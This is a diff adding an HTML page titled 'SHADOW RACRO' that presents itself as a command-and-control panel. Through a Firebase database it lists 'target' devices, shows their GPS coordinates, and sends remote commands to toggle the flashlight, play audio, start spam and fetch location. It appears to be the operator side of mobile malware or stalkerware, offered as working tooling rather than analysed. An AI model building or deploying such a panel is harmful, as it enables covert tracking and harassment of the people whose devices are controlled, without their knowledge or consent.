@@ -1,0 +1,52 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>SHADOW RACRO v1.0 | ADMIN PANEL</title>
+    <script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-app.js"></script>
+    <script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-database.js"></script>
+    <style>
+        body { background: #111; color: #0f0; font-family: monospace; padding: 20px; }
+        .target-card { border: 1px solid #0f0; padding: 20px; margin-bottom: 20px; background: #000; border-radius: 10px; }
+        .controls button { background: #0f0; color: #000; border: none; padding: 8px 15px; margin: 5px; font-weight: bold; cursor: pointer; }
+        .controls button.stop { background: #f00; color: #fff; }
+    </style>
+</head>
+<body>
+    <h1>[SHADOW RACRO - COMMAND & CONTROL]</h1>
+    <div id="list"></div>
+
+<script>
+    const firebaseConfig = { /* SAMA KAYA DI ATAS */ };
+    firebase.initializeApp(firebaseConfig);
+    const db = firebase.database();
+
+    db.ref('shadow').on('value', (snap) => {
+        const list = document.getElementById('list');
+        list.innerHTML = "";
+        snap.forEach(child => {
+            const name = child.key;
+            const data = child.val();
+            list.innerHTML += `
+                <div class="target-card">
+                    <h3>DEVICE: ${name} [${data.status}]</h3>
+                    <p>LOCATION: ${data.lat || '??'}, ${data.lng || '??'}</p>
+                    <div class="controls">
+                        <button onclick="cmd('${name}','flash_on')">FLASH ON</button>
+                        <button onclick="cmd('${name}','flash_off')" class="stop">FLASH OFF</button>
+                        <button onclick="cmd('${name}','play_song')">MP3 ON</button>
+                        <button onclick="cmd('${name}','stop_song')" class="stop">MP3 OFF</button>
+                        <button onclick="cmd('${name}','spam_start')">SPAM ON</button>
+                        <button onclick="cmd('${name}','spam_stop')" class="stop">SPAM STOP</button>
+                        <button onclick="cmd('${name}','get_loc')">GET LOCATION</button>
+                    </div>
+                </div>
+            `;
+        });
+    });
+
+    function cmd(target, command) {
+        db.ref('shadow/' + target).update({ cmd: command });
+    }
+</script>
+</body>
+</html>
